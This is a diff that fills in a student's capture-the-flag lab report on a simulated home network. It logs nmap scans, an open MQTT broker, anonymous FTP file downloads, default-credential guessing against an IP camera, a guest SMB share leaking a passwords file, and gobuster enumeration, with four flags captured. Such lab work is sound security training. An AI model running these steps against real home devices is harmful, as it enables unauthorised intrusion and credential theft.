@@ -678,10 +678,14 @@ Add or remove rows as needed. "Vulnerability" is often N/A for tooling labs
 
 | # | Command | What it does | Why / what it revealed | Vulnerability exploited (or N/A) |
 |---|---------|--------------|------------------------|----------------------------------|
-| 1 | `<command>` | `<one-line description>` | `<why you ran it here>` | `<N/A or the weakness>` |
-| 2 | `<command>` | `<...>` | `<...>` | `<...>` |
-| 3 | `<command>` | `<...>` | `<...>` | `<...>` |
-<!-- ...add rows... -->
+| 1 | `nmap -sn 10.137.0.0/28` | `Shows which addresses are available` | `To see how many networks there were` | `N/A` |
+| 2 | `nmap -sV -p- 10.137.0.X` | `To see the service names, versions and banners` | `Can read which ports and services are available with -t "#" to subscribe to mutli-level wildcard topic` | `N/A` |
+| 3 | `mosquitto_sub -h 10.137.0.13 -p 1883 -t "#"` | `Connect to MQTT broker running on host with a specific port` | `To inspect the message payload` | `` |
+| 4 | `ftp 10.137.0.12 21` | `connects to an open port with file transfer protocol` | `Saw that a port was open with file transfer` | `no authentication required` |
+| 5 | `ftp> get router_config_backup.txt` | `transfer a file from the guest to the host` | `Saw a juicy file name and I wanted to read its inputs (with flag)` | `no password protection or security on router_config_back file` |
+| 6 | `curl -u admin:12345 http://10.137.0.11/live/` | `connect to a http server with credentials on a specific ip address` | `with a commonly used password it revealed the flag` | `commonly used password exploited` |
+| 7 | `` | `` | `` | `` |
+| 4 | `` | `` | `` | `` |  
 
 ## 3. Reproduce it
 <!--
@@ -689,11 +693,263 @@ A short, ordered list (or a small script) that a TA could follow to reproduce
 your result from the downloaded artifact. Keep it copy-pasteable.
 -->
 ```bash
-# <step 1>
-# <step 2>
+# nmap -sn 10.137.0.0/28
+# nmap -sV -p- 10.137.0.10
+# nmap -sV -p- 10.137.0.11
+# 
 # <step 3>
 ```
 
 ## 4. Notes / what tripped you up (optional)
 <!-- Anything worth recording: a dead end, a gotcha, a tool you learned. -->
 \<optional>
+
+
+---
+
+## Results from commands
+
+### nmap -sn 10.137.0.0/28
+```Find which addresses are alive on the server```
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-12-01 12:06 GMT
+Nmap scan report for 10.137.0.1 -> ends in 1 = broadcast address
+Host is up (0.00023s latency).
+Nmap scan report for 10.137.0.10
+Host is up (0.00018s latency).
+Nmap scan report for 10.137.0.11
+Host is up (0.000068s latency).
+Nmap scan report for 10.137.0.12
+Host is up (0.00012s latency).
+Nmap scan report for 10.137.0.13
+Host is up (0.00014s latency).
+Nmap scan report for icyb-jumphost (10.137.0.14)
+Host is up (0.000039s latency).
+Nmap done: 16 IP addresses (6 hosts up) scanned in 1.31 seconds
+
+### nmap -sV -p- 10.137.0.10
+``` This lists the service names, versions, and banners tells me what each machine is! ```
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-12-01 12:10 GMT
+Nmap scan report for 10.137.0.10
+Host is up (0.00019s latency).
+Not shown: 65532 closed tcp ports (conn-refused)
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+80/tcp   open  http    nginx
+8200/tcp open  upnp    MiniDLNA 1.3.3 (OS: Debian; DLNADOC 1.50; UPnP 1.0)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+### nmap -sV -p- 10.137.0.11
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-12-01 12:17 GMT
+Nmap scan report for 10.137.0.11
+Host is up (0.00017s latency).
+Not shown: 65532 closed tcp ports (conn-refused)
+PORT    STATE SERVICE VERSION
+22/tcp  open  ssh     OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+80/tcp  open  http    nginx (reverse proxy)
+554/tcp open  rtsp?
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port554-TCP:V=7.94SVN%I=7%D=12/1%Time=6B0EBAE1%P=x86_64-pc-linux-gnu%r(
+SF:NULL,5F,"RTSP/1\.0\x20200\x20OK\r\nServer:\x20HydraCam/RTSP\x201\.0\r\n
+SF:CSeq:\x201\r\nPublic:\x20OPTIONS,\x20DESCRIBE,\x20SETUP,\x20PLAY\r\n\r\
+SF:n");
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 13.14 seconds
+
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 8.14 second
+
+## nmap -sV -p- 10.137.0.12
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-12-01 12:18 GMT
+Nmap scan report for 10.137.0.12
+Host is up (0.00023s latency).
+Not shown: 65531 closed tcp ports (conn-refused)
+PORT    STATE SERVICE     VERSION
+**21/tcp  open  ftp         vsftpd 2.0.8 or later**
+22/tcp  open  ssh         OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+139/tcp open  netbios-ssn Samba smbd 4.6.2
+445/tcp open  netbios-ssn Samba smbd 4.6.2
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 13.07 seconds
+
+## nmap -sV -p- 10.137.0.13
+Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-12-01 12:20 GMT
+Nmap scan report for 10.137.0.13
+Host is up (0.00018s latency).
+Not shown: 65532 closed tcp ports (conn-refused)
+PORT     STATE SERVICE                  VERSION
+22/tcp   open  ssh                      OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+80/tcp   open  http                     nginx
+1883/tcp open  mosquitto version 2.0.21
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 15.15 seconds
+
+## mosquitto_sub -h 10.137.0.13 -p 1883 -t "#"
+online
+**L7FLAG{mqtt_0p3n_br0k3r_sub}**
+21.5C
+locked
+^C
+
+* This connects to an MQTT broker
+* * MQTT broker: is a central service that receives messages from sending devices and routes them to the right receiving devices over the MQTT protocol
+
+## ftp 10.137.0.13 21
+* Tried to connect to the SSH ip address on port 21
+* connection refused
+* **wrong ip address**
+
+## ftp 10.137.0.12 21
+* username: anonymous
+
+## ftp> ls
+229 Entering Extended Passive Mode (|||10710|)
+150 Here comes the directory listing.
+-rw-rw-r--    1 0        0              56 Sep 19 20:55 README.txt
+drwxrwxr-x    2 0        0            4096 Sep 19 20:55 backups
+
+## ftp> get README.txt
+ftp> get README.txt
+local: README.txt remote: README.txt
+229 Entering Extended Passive Mode (|||22445|)
+150 Opening BINARY mode data connection for README.txt (56 bytes).
+100% |*******************************************|    56      658.88 KiB/s    00:00 ETA
+226 Transfer complete.
+56 bytes received in 00:00 (205.59 KiB/s
+
+## ftp> get router_config_backup.txt
+local: router_config_backup.txt remote: router_config_backup.txt
+229 Entering Extended Passive Mode (|||14600|)
+150 Opening BINARY mode data connection for router_config_backup.txt (165 bytes).
+100% |*******************************************|   165      266.33 KiB/s    00:00 ETA
+
+## curl http://10.137.0.11/live/
+<html>
+<head><title>401 Authorization Required</title></head>
+<body>
+<center><h1>401 Authorization Required</h1></center>
+<hr><center>nginx</center>
+</body>
+</html>
+
+## curl -u admin:admin http://10.137.0.11
+<!DOCTYPE html>
+<html><head><title>IPCam :: FrontDoor</title></head>
+<body style="font-family:sans-serif">
+<h2>HydraCam HD-720 IP Camera</h2>
+<p>Firmware: GoAhead-Webs 2.5 &nbsp; Location: Front Door &nbsp; Gateway: 10.137.0.1</p>
+<p>Live view requires authentication: <a href="/live/">/live/</a></p>
+</body></html>
+
+## curl -u admin:admin http://10.137.0.11/live
+<html>
+<head><title>301 Moved Permanently</title></head>
+<body>
+<center><h1>301 Moved Permanently</h1></center>
+<hr><center>nginx</center>
+</body>
+</html>
+
+## curl -u admin:12345 http://10.137.0.11/live/
+<!DOCTYPE html>
+<html><head><title>HydraCam :: Live</title></head>
+<body style="font-family:sans-serif">
+<h2>Live Camera Feed - Front Door</h2>
+<p>Stream: rtsp://10.137.0.11:554/stream1</p>
+<!-- admin console token: L7FLAG{d3fault_c4m_adm1n_12345} -->
+</body></html>
+
+## curl http://10.137.0.10
+<!DOCTYPE html>
+<html><head><title>LivingRoom-TV :: Settings</title></head>
+<body style="font-family:sans-serif">
+<h2>LivingRoom Smart TV</h2>
+<p>Model: VuTech VT-550 &nbsp; Software: 2.3.1 &nbsp; Gateway: 10.137.0.1 (HomeGate 2000)</p>
+<p>DLNA media sharing: <b>enabled</b> (port 8200)</p>
+<p><a href="/settings/">Advanced Settings</a></p>
+</body></html>
+
+## curl -u admin:admin123456789 http://10.137.0.10/settings/
+<html>
+<head><title>403 Forbidden</title></head>
+<body>
+<center><h1>403 Forbidden</h1></center>
+<hr><center>nginx</center>
+</body>
+</html>
+
+## smbclient -L //10.137.0.12 -N
+
+	Sharename       Type      Comment
+	---------       ----      -------
+	print$          Disk      Printer Drivers
+	family_docs     Disk      
+	IPC$            IPC       IPC Service (Samba 4.22.11-Debian-4.22.11+dfsg-0+deb13u1)
+	nobody          Disk      Home Directories
+SMB1 disabled -- no workgroup available
+
+## smbclient //10.137.0.12/family_docs -N
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Sat Sep 19 20:55:50 2026
+  ..                                  D        0  Sat Sep 19 20:55:50 2026
+  README.txt                          N       51  Sat Sep 19 20:55:50 2026
+  private                             D        0  Sat Sep 19 20:55:50 2026
+
+		7669788 blocks of size 1024. 5783432 blocks available
+smb: \> cat private
+cat: command not found
+smb: \> cd ./private\
+smb: \private\> ls
+  .                                   D        0  Sat Sep 19 20:55:50 2026
+  ..                                  D        0  Sat Sep 19 20:55:50 2026
+  passwords.txt                       N      166  Sat Sep 19 20:55:50 2026
+
+		7669788 blocks of size 1024. 5783432 blocks available
+
+## smb: \private\> get passwords.txt
+getting file \private\passwords.txt of size 166 as passwords.txt (162,1 KiloBytes/sec) (average 162,1 KiloBytes/sec)
+
+## cat passwords.txt
+Household accounts (do not share!)
+--------------------------------
+wifi: HomeGate2000 / summer2019
+nas_admin: admin / hydranas
+smb_flag=L7FLAG{smb_gu3st_sh4re_l34k}
+
+## gobuster dir -u http://10.137.0.13/api/ -w /usr/share/dirb/wordlists/common.txt -x json
+===============================================================
+Gobuster v3.6
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.137.0.13/api/
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/dirb/wordlists/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.6
+[+] Extensions:              json
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+/config.json          (Status: 200) [Size: 147]
+Progress: 9228 / 9230 (99.98%)
+===============================================================
+Finished
+===============================================================
+
+## curl http://10.137.0.13/api/config.json
+{
+  "device": "SmartLink Home Hub",
+  "mqtt_broker": "10.137.0.13:1883",
+  "api_version": "1.4.2",
+  "debug_key": "L7FLAG{sm4rt_hub_ap1_c0nf1g}"
+}
+
